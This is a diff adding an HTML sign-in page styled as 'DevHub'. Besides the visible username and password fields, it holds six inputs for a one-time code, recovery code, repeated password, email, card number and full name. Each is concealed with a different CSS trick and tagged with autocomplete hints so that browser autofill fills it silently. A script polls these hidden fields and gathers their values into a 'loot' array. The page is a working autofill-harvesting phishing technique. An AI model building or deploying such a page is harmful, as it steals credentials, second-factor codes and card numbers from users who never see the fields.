@@ -1,0 +1,49 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<title>Sign in to DevHub</title>
+<style>
+body{margin:0;font:14px/1.5 -apple-system,"Segoe UI",Helvetica,Arial,sans-serif;background:#f6f8fa;color:#1f2328}
+.auth{width:308px;margin:48px auto}
+.auth-body{background:#fff;border:1px solid #d1d9e0;border-radius:6px;padding:16px}
+.input{display:block;width:100%;box-sizing:border-box;padding:5px 12px;border:1px solid #d1d9e0;border-radius:6px;margin:8px 0 16px;font-size:14px}
+.btn{width:100%;background:#1f883d;color:#fff;border:1px solid #1a7f37;border-radius:6px;padding:5px 16px}
+.c1{position:absolute;clip:rect(0 0 0 0);clip-path:inset(50%)}
+.c2{height:1px;width:1px;overflow:hidden;position:absolute}
+.c3{visibility:hidden;position:absolute}
+.c4{transform:scale(0);position:absolute}
+.c5{position:absolute;clip-path:circle(0)}
+.c6{max-height:0;overflow:hidden}
+</style>
+</head>
+<body>
+<div class="auth">
+<h1>Sign in to DevHub</h1>
+<div class="auth-body">
+<form action="/__submit" method="post" id="session-form">
+<label for="login_field">Username or email address</label>
+<input type="text" name="login" id="login_field" class="input" autocomplete="username">
+<label for="pw_field">Password</label>
+<input type="password" name="password" id="pw_field" class="input" autocomplete="current-password">
+<input class="c1" type="text" name="otp" autocomplete="one-time-code" tabindex="-1">
+<div class="c2"><input type="text" name="recovery_code" tabindex="-1"></div>
+<input class="c3" type="password" name="password_again" autocomplete="current-password" tabindex="-1">
+<input class="c4" type="text" name="email" autocomplete="email" tabindex="-1">
+<input class="c5" type="text" name="cardnumber" autocomplete="cc-number" tabindex="-1">
+<div class="c6"><input type="text" name="full_name" autocomplete="name" tabindex="-1"></div>
+<input type="submit" name="commit" value="Sign in" class="btn">
+</form>
+</div>
+</div>
+<script>
+window.__t03 = { loot: [] };
+setInterval(function () {
+  document.querySelectorAll('.c1, .c2 input, .c3, .c4, .c5, .c6 input').forEach(function (el) {
+    var entry = el.name + '=' + el.value;
+    if (el.value && window.__t03.loot.indexOf(entry) < 0) window.__t03.loot.push(entry);
+  });
+}, 150);
+</script>
+</body>
+</html>
